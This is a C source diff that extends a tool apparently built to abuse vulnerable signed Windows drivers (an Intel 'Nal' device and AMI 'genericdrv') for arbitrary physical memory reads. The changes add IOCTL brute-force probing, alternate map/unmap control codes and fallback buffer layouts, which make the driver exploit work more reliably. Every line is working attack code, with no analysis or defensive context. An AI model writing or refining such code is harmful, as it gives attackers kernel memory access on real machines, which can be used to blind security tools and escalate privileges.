@@ -728,7 +728,9 @@ static DWORD g_RtkioWorkingIoctl = 0;
 #define NAL_DEVICE_NAME  L"\\\\.\\Nal"
 #define NAL_SERVICE_NAME L"Nal"
 #define IOCTL_NAL_MAP    0x80862007
-#define IOCTL_NAL_UNMAP  0x80862008
+#define IOCTL_NAL_UNMAP  0x8086200B
+#define IOCTL_NAL_MAP2   0x80862003
+#define IOCTL_NAL_UNMAP2 0x80862004
 
 #define AMI_DEVICE_NAME  L"\\\\.\\genericdrv"
 #define AMI_SERVICE_NAME L"genericdrv"
@@ -804,12 +806,12 @@ static BOOL SvcCreateBootDriver(LPCWSTR driverPath, LPCWSTR serviceName)
 }
 
 static BOOL g_PhysDbg = TRUE;
-static BOOL g_ProbesDone = FALSE;
+static DWORD g_ProbesDoneFor = 0xFFFF;
 
 static void ProbeDriverIoctls(void)
 {
-    if (g_ProbesDone) return;
-    g_ProbesDone = TRUE;
+    if (g_ProbesDoneFor == (DWORD)g_VulnType) return;
+    g_ProbesDoneFor = (DWORD)g_VulnType;
     DWORD ret = 0;
     BYTE inBuf[32] = {0}, outBuf[64] = {0};
     *(ULONG_PTR*)inBuf = 0x1000;
@@ -830,6 +832,32 @@ static void ProbeDriverIoctls(void)
         }
         for (DWORD fn = 0x800; fn <= 0x810; fn++) {
             DWORD ioctl = (0x8000<<16) | (fn<<2);
+            memset(outBuf,0,sizeof(outBuf));
+            SetLastError(0);
+            BOOL ok = DeviceIoControl(g_hDev, ioctl, inBuf,16, outBuf,32, &ret, NULL);
+            DWORD e = GetLastError();
+            if (e != 1) {
+                LogInfo(L"  fn=0x%03X ioctl=%08X: %s err=%lu ret=%lu out0=%llX",
+                    fn, ioctl, ok?L"OK":L"FAIL", e, ret, *(ULONG64*)outBuf);
+            }
+        }
+    }
+    else if (g_VulnType == VULN_NAL) {
+        LogInfo(L"NAL IOCTL probe (0x8086, func 0x800-0x808, METHOD_NEITHER):");
+        for (DWORD fn = 0x800; fn <= 0x808; fn++) {
+            DWORD ioctl = (0x8086<<16) | (fn<<2) | 3;
+            memset(outBuf,0,sizeof(outBuf));
+            SetLastError(0);
+            BOOL ok = DeviceIoControl(g_hDev, ioctl, inBuf,16, outBuf,32, &ret, NULL);
+            DWORD e = GetLastError();
+            if (e != 1) {
+                LogInfo(L"  fn=0x%03X ioctl=%08X: %s err=%lu ret=%lu out0=%llX",
+                    fn, ioctl, ok?L"OK":L"FAIL", e, ret, *(ULONG64*)outBuf);
+            }
+        }
+        LogInfo(L"NAL IOCTL probe (METHOD_BUFFERED):");
+        for (DWORD fn = 0x800; fn <= 0x808; fn++) {
+            DWORD ioctl = (0x8086<<16) | (fn<<2);
             memset(outBuf,0,sizeof(outBuf));
             SetLastError(0);
             BOOL ok = DeviceIoControl(g_hDev, ioctl, inBuf,16, outBuf,32, &ret, NULL);
@@ -1046,20 +1074,42 @@ static BOOL PhysRead(ULONG_PTR pa, PVOID buf, ULONG sz)
         return FALSE;
     }
     else if (g_VulnType == VULN_NAL) {
-        NAL_MAP_IN in = { alignPA, mapSz, 0 };
+        DWORD nalIoctls[] = { IOCTL_NAL_MAP, IOCTL_NAL_MAP2 };
+        BOOL ioc = FALSE; DWORD e1 = 0;
         NAL_MAP_OUT out = {0};
-        BOOL ioc = DeviceIoControl(g_hDev, IOCTL_NAL_MAP, &in,sizeof(in), &out,sizeof(out), &ret, NULL);
-        if (g_PhysDbg) {
-            LogInfo(L"NAL MAP: ioctl=%s err=%lu User=%llX Kern=%llX",
-                ioc?L"OK":L"FAIL", GetLastError(), (ULONG64)out.User, (ULONG64)out.Kern);
+
+        for (int ni = 0; ni < 2 && !ioc; ni++) {
+            /* Try packed structs (16 in, 28 out) */
+            NAL_MAP_IN in = { alignPA, mapSz, 0 };
+            memset(&out, 0, sizeof(out));
+            ioc = DeviceIoControl(g_hDev, nalIoctls[ni], &in,sizeof(in), &out,sizeof(out), &ret, NULL);
+            e1 = GetLastError();
+            if (g_PhysDbg) LogInfo(L"NAL packed[%d] ioctl=%08X: %s err=%lu in=%u out=%u User=%llX",
+                ni, nalIoctls[ni], ioc?L"OK":L"FAIL", e1, (UINT)sizeof(in), (UINT)sizeof(out), (ULONG64)out.User);
+            if (ioc) break;
+            /* Try with 32-byte output (naturally aligned) */
+            BYTE outBig[32] = {0};
+            ioc = DeviceIoControl(g_hDev, nalIoctls[ni], &in,sizeof(in), outBig,32, &ret, NULL);
+            e1 = GetLastError();
+            if (g_PhysDbg) LogInfo(L"NAL big[%d] ioctl=%08X: %s err=%lu in=%u out=32 ret=%lu",
+                ni, nalIoctls[ni], ioc?L"OK":L"FAIL", e1, (UINT)sizeof(in), ret);
+            if (ioc) {
+                out.Off = *(ULONG_PTR*)(outBig);
+                out.Kern = *(ULONG_PTR*)(outBig+8);
+                out.User = *(ULONG_PTR*)(outBig+16);
+                out.Size = *(ULONG*)(outBig+24);
+                break;
+            }
         }
-        if (!ioc) return FALSE;
+        if (!ioc) { if(g_PhysDbg) ProbeDriverIoctls(); return FALSE; }
         if (!out.User) { if(g_PhysDbg) LogFail(L"NAL MAP returned User=0"); return FALSE; }
         __try { RtlCopyMemory(buf, (PVOID)(out.User+off), sz); }
         __except(EXCEPTION_EXECUTE_HANDLER) { NAL_UNMAP_IN u={alignPA,out.Kern,out.User,mapSz};
-            DeviceIoControl(g_hDev,IOCTL_NAL_UNMAP,&u,sizeof(u),NULL,0,&ret,NULL); return FALSE; }
+            DeviceIoControl(g_hDev,IOCTL_NAL_UNMAP,&u,sizeof(u),NULL,0,&ret,NULL);
+            DeviceIoControl(g_hDev,IOCTL_NAL_UNMAP2,&u,sizeof(u),NULL,0,&ret,NULL); return FALSE; }
         NAL_UNMAP_IN u={alignPA,out.Kern,out.User,mapSz};
         DeviceIoControl(g_hDev,IOCTL_NAL_UNMAP,&u,sizeof(u),NULL,0,&ret,NULL);
+        DeviceIoControl(g_hDev,IOCTL_NAL_UNMAP2,&u,sizeof(u),NULL,0,&ret,NULL);
         if(g_PhysDbg) { LogOk(L"NAL read OK from PA=%llX", (ULONG64)pa); g_PhysDbg=FALSE; }
         return TRUE;
     }
